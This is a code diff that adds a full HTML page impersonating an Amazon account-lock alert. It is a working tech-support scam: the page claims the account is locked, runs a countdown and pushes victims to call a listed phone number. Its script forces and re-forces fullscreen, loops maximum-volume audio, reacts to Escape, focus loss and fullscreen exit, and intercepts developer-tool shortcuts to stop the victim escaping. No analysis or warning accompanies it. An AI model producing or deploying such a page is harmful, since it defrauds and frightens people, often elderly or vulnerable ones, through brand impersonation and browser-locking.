@@ -1,0 +1,197 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Amazon Alert</title>
+  <style>
+    html, body {
+      height: 100%;
+      margin: 0;
+      padding: 0;
+      background: #181818;
+      font-family: Arial, sans-serif;
+      overflow: hidden;
+      user-select: none;
+      -webkit-user-select: none;
+      -moz-user-select: none;
+      -ms-user-select: none;
+      cursor: not-allowed;
+      transition: background 0.1s;
+    }
+    #overlay {
+      position: fixed;
+      top: 0; left: 0; right: 0; bottom: 0;
+      width: 100vw;
+      height: 100vh;
+      background: rgba(24,24,24,0.98);
+      z-index: 9999;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+    .alert-container {
+      width: 400px;
+      background: #fff;
+      border-radius: 18px;
+      border: 2px solid #e47911;
+      box-shadow: 0 0 20px #000;
+      padding: 32px 24px 24px 24px;
+      text-align: center;
+      position: relative;
+      z-index: 10001;
+    }
+    .alert-container h1 {
+      color: #e47911;
+      margin-bottom: 16px;
+      user-select: none;
+    }
+    .alert-container .amazon-logo {
+      width: 150px;
+      margin-bottom: 8px;
+      user-select: none;
+      pointer-events: none;
+    }
+    .countdown {
+      font-size: 3em;
+      color: #e47911;
+      font-weight: bold;
+      margin: 24px 0;
+      user-select: none;
+    }
+    .login-btn {
+      background: #f6a700;
+      color: #fff;
+      font-size: 1.2em;
+      padding: 16px 40px;
+      border: none;
+      border-radius: 8px;
+      margin-top: 20px;
+      font-weight: bold;
+      box-shadow: 0 2px 8px #e47911;
+      cursor: pointer;
+    }
+    .support {
+      margin-top: 18px;
+      font-size: 1.1em;
+    }
+    .phone-number {
+      font-size: 2em;
+      color: #0073bb;
+      font-weight: bold;
+      display: block;
+      margin: 8px 0 0 0;
+    }
+    .note {
+      margin-top: 32px;
+      font-size: 0.9em;
+      color: #777;
+      user-select: none;
+    }
+    ::selection {
+      background: transparent;
+    }
+  </style>
+</head>
+<body>
+  <div id="overlay">
+    <div class="alert-container" id="alert">
+      <img class="amazon-logo" src="https://upload.wikimedia.org/wikipedia/commons/a/a9/Amazon_logo.svg" alt="Amazon Logo">
+      <h1>Amazon Alert</h1>
+      <div>
+        Unusual activity detected on your Amazon account.<br>
+        For your security, your account has been temporarily locked.
+      </div>
+      <div style="margin-top:18px;">
+        Immediate login is required to verify your identity and avoid permanent suspension.
+      </div>
+      <div class="countdown" id="countdown">10:00</div>
+      <div class="support">
+        If you are unable to log in, please contact our support team at our <strong style="font-size: 1.1em;">TOLL FREE NUMBER</strong>:<br>
+        <span class="phone-number">+1 423 661 7707</span> for immediate assistance.
+      </div>
+      <button class="login-btn" id="loginBtn">Login</button>
+      <div class="note">
+        (Closing or leaving this page will not dismiss this alert.)
+      </div>
+    </div>
+  </div>
+  <audio id="hackAudio" preload="auto" loop>
+    <source src="https://cdn.pixabay.com/audio/2022/10/16/audio_142b0f2f3e.mp3" type="audio/mpeg">
+  </audio>
+  <script>
+    // Countdown logic
+    let time = 600; // 10 minutes in seconds
+    const countdownEl = document.getElementById("countdown");
+    function updateCountdown() {
+      let min = Math.floor(time / 60);
+      let sec = time % 60;
+      countdownEl.textContent = `${min.toString().padStart(2,'0')}:${sec.toString().padStart(2,'0')}`;
+      if (time > 0) time--;
+    }
+    setInterval(updateCountdown, 1000);
+
+    // Fullscreen and sound logic
+    const hackAudio = document.getElementById("hackAudio");
+    hackAudio.volume = 1.0; // max volume
+
+    function playAudio() {
+      hackAudio.currentTime = 0;
+      hackAudio.play();
+    }
+    function enterFullscreen() {
+      let el = document.documentElement;
+      if (el.requestFullscreen) {
+        el.requestFullscreen();
+      } else if (el.webkitRequestFullscreen) {
+        el.webkitRequestFullscreen();
+      } else if (el.msRequestFullscreen) {
+        el.msRequestFullscreen();
+      }
+    }
+    function keepFullscreen() {
+      if (!document.fullscreenElement && !document.webkitFullscreenElement && !document.msFullscreenElement) {
+        enterFullscreen();
+        playAudio();
+      }
+    }
+    function triggerAggression() {
+      enterFullscreen();
+      playAudio();
+      window.focus();
+    }
+    setInterval(keepFullscreen, 500);
+
+    hackAudio.addEventListener('ended', playAudio);
+
+    window.onload = () => {
+      setTimeout(triggerAggression, 200);
+    };
+
+    document.addEventListener('fullscreenchange', () => {
+      if (!document.fullscreenElement) {
+        setTimeout(triggerAggression, 100);
+      }
+    });
+    document.addEventListener('webkitfullscreenchange', () => {
+      if (!document.webkitFullscreenElement) {
+        setTimeout(triggerAggression, 100);
+      }
+    });
+    document.addEventListener('keydown', (e) => {
+      if (e.key === 'Escape') {
+        setTimeout(triggerAggression, 100);
+      }
+      if (
+        (e.key === 'F12') ||
+        (e.ctrlKey && e.shiftKey && ['I','C','J'].includes(e.key.toUpperCase()))
+      ) {
+        block(e);
+        setTimeout(triggerAggression, 100);
+      }
+    });
+    window.addEventListener('blur', () => {
+      setTimeout(()=>{window.focus(); triggerAggression();}, 100);
+    });
+  </script>
+</body>
+</html>
